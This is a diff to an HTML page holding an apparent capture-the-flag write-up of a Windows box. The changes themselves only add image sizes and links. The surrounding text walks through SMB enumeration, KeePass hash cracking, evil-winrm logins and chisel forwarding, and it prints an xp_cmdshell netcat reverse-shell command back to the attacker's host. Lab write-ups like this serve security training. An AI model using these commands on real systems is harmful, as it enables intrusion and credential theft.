@@ -83,7 +83,7 @@
 <span class="hit">HR      READ</span>
 <span class="p">$</span> smbclient -U guest //$target/HR     <span class="c"># prompt OFF, mget *</span></pre></div>
       <p>Three files mattered. <code>employees.eml</code> (Fred Green to HR) gave the temporary password every new hire gets, <span class="rd" title="Redacted">REDACTEDXX</span>, and said users must change it at first login. <code>New_Employees.pdf</code> listed four new starters, and <code>Recommendation.doc</code> added one more name. The email addresses showed the username format, <code>first.last</code>.</p>
-      <figure><img src="img/01-new-employees.png" alt="HR memo listing four new employees: Alvin Glein, Jen Daya, Tim Torner, Jose Castillo" loading="lazy"><figcaption>Fig. 1 · New_Employees.pdf from the HR share</figcaption></figure>
+      <figure><img width="674" height="610" src="img/01-new-employees.png" alt="HR memo listing four new employees: Alvin Glein, Jen Daya, Tim Torner, Jose Castillo" loading="lazy"><figcaption>Fig. 1 · New_Employees.pdf from the HR share</figcaption></figure>
     </div>
   </div>
 
@@ -101,7 +101,7 @@
 <span class="c">[+] WIN-0MTGMLVOBBO\shams.elmarakshi:… (Guest)</span></pre></div>
       <div class="why"><b>Reading the output</b>A <code>(Guest)</code> result isn't a hit: the account doesn't exist and SMB fell back to guest. Only <code>tim.torner</code> and <code>jose.castillo</code> are real. Fred failing is useful too: he exists.</div>
       <p><code>tim.torner</code> is a junior helpdesk user, and helpdesk can read the <code>IT</code> share. Jose couldn't.</p>
-      <figure><img src="img/02-it-share.png" alt="smbclient listing of the IT share: install guides, Database.kdb, PsExec64, putty" loading="lazy"><figcaption>Fig. 2 · the IT share, with Database.kdb in the middle</figcaption></figure>
+      <figure><img width="959" height="624" src="img/02-it-share.png" alt="smbclient listing of the IT share: install guides, Database.kdb, PsExec64, putty" loading="lazy"><figcaption>Fig. 2 · the IT share, with Database.kdb in the middle</figcaption></figure>
     </div>
   </div>
 
@@ -114,7 +114,7 @@
 <span class="p">$</span> hashcat -m 13400 hash.txt /usr/share/wordlists/rockyou.txt
 <span class="c">…:</span><span class="rd" title="Redacted">REDACTEDXX</span>
 <span class="p">$</span> evil-winrm -i $target -u fred.green -p '&lt;fred_pass&gt;'</pre></div>
-      <figure><img src="img/03-keepass-entries-redacted.png" alt="KeePass database with three entries: Fred Green, testaccount, legacyadmin; passwords redacted" loading="lazy"><figcaption>Fig. 3 · three entries, two of them decoys (passwords redacted)</figcaption></figure>
+      <figure><img width="520" height="233" src="img/03-keepass-entries-redacted.png" alt="KeePass database with three entries: Fred Green, testaccount, legacyadmin; passwords redacted" loading="lazy"><figcaption>Fig. 3 · three entries, two of them decoys (passwords redacted)</figcaption></figure>
       <p>Fred's entry was real; <code>testaccount</code> and <code>legacyadmin</code> were decoys. Fred has WinRM, and the user flag was on his desktop.</p>
     </div>
   </div>
@@ -124,7 +124,7 @@
     <div>
       <h3>The service the outside scan never saw</h3>
       <p>Fred is a plain user: Medium integrity, no useful privileges, no access to the admin profiles. A <code>C:\SQL2025</code> folder hinted at SQL Server, and <code>netstat</code> showed it listening on 1433.</p>
-      <figure><img src="img/04-netstat-1433.png" alt="netstat output with port 1433 listening highlighted" loading="lazy"><figcaption>Fig. 4 · 1433 listening locally</figcaption></figure>
+      <figure><img width="689" height="136" src="img/04-netstat-1433.png" alt="netstat output with port 1433 listening highlighted" loading="lazy"><figcaption>Fig. 4 · 1433 listening locally</figcaption></figure>
       <p>I forwarded it back to my machine with chisel. Evil-WinRM's <code>upload</code> wouldn't move the binary, so I served it over HTTP:</p>
       <div class="term"><div class="bar"><span>chisel reverse forward</span><button class="cp">copy</button></div><pre><span class="c"># kali</span>
 <span class="p">$</span> python3 -m http.server 8000
@@ -160,7 +160,7 @@ Invoke-WebRequest -Uri http://$LHOST:8000/chisel.exe -OutFile .\chisel.exe
         <li><span class="sev crit">Try 5</span><div><b>Same file, <code>-e cmd.exe</code></b><span class="fix">Shell.</span></div></li>
       </ul>
       <div class="term"><div class="bar"><span>the one that worked</span><button class="cp">copy</button></div><pre>xp_cmdshell "cmd /c C:\ProgramData\nc.exe -e cmd.exe $LHOST 9001"</pre></div>
-      <figure><img src="img/05-xp-cmdshell-reverse-shell.png" alt="Left: netcat listener receiving a Windows cmd shell. Right: xp_cmdshell downloading nc64.exe and launching it" loading="lazy"><figcaption>Fig. 5 · listener on the left, xp_cmdshell on the right</figcaption></figure>
+      <figure><img width="1919" height="1047" src="img/05-xp-cmdshell-reverse-shell.png" alt="Left: netcat listener receiving a Windows cmd shell. Right: xp_cmdshell downloading nc64.exe and launching it" loading="lazy"><figcaption>Fig. 5 · listener on the left, xp_cmdshell on the right</figcaption></figure>
     </div>
   </div>
 
@@ -174,7 +174,7 @@ Invoke-WebRequest -Uri http://$LHOST:8000/chisel.exe -OutFile .\chisel.exe
 <span class="hit">Command line arguments: admin@10.0.0.1 -p </span><span class="rd" title="Redacted">REDACTEDXX</span>
 <span class="p">$</span> evil-winrm -i $target -u sysadmin -p '&lt;sysadmin_pass&gt;'</pre></div>
       <p>Someone typed the password after <code>-p</code>, which for SSH is the <em>port</em> flag. It was also sysadmin's Windows password.</p>
-      <figure><img src="img/06-sysadmin-winrm-redacted.png" alt="evil-winrm session as sysadmin, password redacted" loading="lazy"><figcaption>Fig. 6 · WinRM as sysadmin (password redacted)</figcaption></figure>
+      <figure><img width="958" height="248" src="img/06-sysadmin-winrm-redacted.png" alt="evil-winrm session as sysadmin, password redacted" loading="lazy"><figcaption>Fig. 6 · WinRM as sysadmin (password redacted)</figcaption></figure>
       <div class="why"><b>In hindsight</b>Once <code>xp_cmdshell</code> ran as sysadmin I didn't need a shell at all. <code>xp_cmdshell "copy …\ssh.lnk C:\ProgramData\"</code> would have fetched the file directly.</div>
     </div>
   </div>
@@ -203,6 +203,14 @@ Invoke-WebRequest -Uri http://$LHOST:8000/chisel.exe -OutFile .\chisel.exe
     <li>Windows reverse shells: <code>-e cmd.exe</code>, never <code>sh</code>; stage binaries in <code>C:\ProgramData</code> or <code>C:\Users\Public</code>.</li>
     <li>Ask “do I even need a shell?” once I already have command execution.</li>
   </ul>
+</section>
+
+<section id="more"><span class="eyebrow">Keep reading</span><h2>Related case files</h2>
+<ul>
+<li><a href="/writeups/edge/">Edge: browser memory and a kiosk escape to local admin</a></li>
+<li><a href="/writeups/martiniad/">MartiniAD: null SMB session and Kerberoasting to an NTDS dump</a></li>
+<li><a href="/writeups/kitsune/">Kitsune: ADCS ESC13, DPAPI and gMSA to Domain Admin</a></li>
+</ul>
 </section>
 
 <footer>
